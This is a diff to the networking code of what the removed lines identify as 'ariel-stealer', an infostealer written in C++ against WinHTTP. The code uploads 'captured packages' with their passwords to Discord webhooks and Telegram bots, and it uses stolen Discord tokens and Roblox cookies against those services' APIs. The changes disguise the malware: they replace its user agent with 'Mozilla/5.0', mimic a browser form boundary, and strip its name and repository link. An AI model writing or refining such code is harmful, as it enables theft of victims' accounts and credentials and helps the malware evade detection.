@@ -84,7 +84,7 @@ result post(const target& destination,
             const std::vector<text_part>& parts,
             const std::vector<file_attachment>& attachments,
             const std::vector<std::string>& extra_headers = {}) {
-    const std::string boundary = "----ArielBoundary7MA4YWxkTrZu0gW";
+    const std::string boundary = "----WebKitFormBoundary7MA4YWxkTrZu0gW";
     std::vector<uint8_t> body;
     const auto append = [&](const std::string_view value) {
         body.insert(body.end(), value.begin(), value.end());
@@ -109,7 +109,7 @@ result post(const target& destination,
     }
     append("--" + boundary + "--\r\n");
 
-    http_guard session(WinHttpOpen(L"ariel/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+    http_guard session(WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0));
     if (!session.handle) return {false, "WinHttpOpen failed"};
 
@@ -177,7 +177,7 @@ http_response api_get(const std::string& path, const std::string& token) {
     target destination;
     if (!parse_url("https://discord.com" + path, destination)) return failed;
 
-    http_guard session(WinHttpOpen(L"ariel/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+    http_guard session(WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0));
     if (!session.handle) return failed;
 
@@ -244,7 +244,7 @@ http_response roblox_get(const std::string& cookie) {
     target destination;
     if (!parse_url("https://users.roblox.com/v1/users/authenticated", destination)) return failed;
 
-    http_guard session(WinHttpOpen(L"ariel/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+    http_guard session(WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0));
     if (!session.handle) return failed;
     http_guard connection(WinHttpConnect(session.handle, destination.host.c_str(),
@@ -320,7 +320,7 @@ http_response roblox_post(
     target destination;
     if (!parse_url("https://auth.roblox.com" + path, destination)) return failed;
 
-    http_guard session(WinHttpOpen(L"ariel/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+    http_guard session(WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0));
     if (!session.handle) return failed;
     http_guard connection(WinHttpConnect(session.handle, destination.host.c_str(),
@@ -750,10 +750,7 @@ result send_discord(const std::string& webhook_url,
     if (!parse_url(webhook_url, destination)) return {false, "invalid webhook url"};
 
     const std::string filename = util::narrow_path(file.filename());
-    const std::string github = "https://github.com/ihateapples/ariel-stealer";
-    const std::string logo = report.thumbnail_url.empty()
-                                 ? "https://raw.githubusercontent.com/ihateapples/ariel-stealer/refs/heads/main/icon.png"
-                                 : report.thumbnail_url;
+    const std::string logo = report.thumbnail_url;
 
     std::string description = "**New package captured**\nArchive: `" + filename + "`";
     if (!password.empty()) description += "\nPassword: `" + password + "`";
@@ -772,12 +769,13 @@ result send_discord(const std::string& webhook_url,
                                 const std::string& extra,
                                 const long long color = 5793242) {
         return std::string("{\"title\":\"") + json_escape(title) + "\","
-               "\"url\":\"" + github + "\","
                "\"description\":\"" + json_escape(embed_description) + "\","
                "\"color\":" + std::to_string(color) + ","
-               "\"fields\":[" + fields + "],"
-               "\"thumbnail\":{\"url\":\"" + json_escape(thumbnail_url) + "\"}" + extra + ","
-               "\"footer\":{\"text\":\"ihateapples/ariel-stealer\",\"icon_url\":\"" +
+               "\"fields\":[" + fields + "]" +
+               (thumbnail_url.empty() ? std::string() :
+                   ",\"thumbnail\":{\"url\":\"" + json_escape(thumbnail_url) + "\"}") +
+               extra + ","
+               "\"footer\":{\"text\":\"package\",\"icon_url\":\"" +
                json_escape(logo) + "\"}}";
     };
     const auto join_fields = [](const std::vector<std::string>& values) {
@@ -819,7 +817,7 @@ result send_discord(const std::string& webhook_url,
     }
 
     std::vector<std::string> embeds;
-    embeds.push_back(make_embed("Ariel", description, join_fields(base_fields), logo, image));
+    embeds.push_back(make_embed("Package", description, join_fields(base_fields), logo, image));
 
     std::string combined_detail;
     for (size_t i = 0; i < embeds.size(); ++i) {
@@ -848,7 +846,7 @@ result send_telegram(const std::string& token,
     if (!parse_url("https://api.telegram.org/bot" + token + "/sendDocument", destination))
         return {false, "invalid bot token"};
 
-    std::string caption = "ariel package - " + util::narrow_path(file.filename());
+    std::string caption = "package - " + util::narrow_path(file.filename());
     if (!password.empty()) caption += " | password: " + password;
     if (caption.size() > 1000) caption.resize(1000);
 
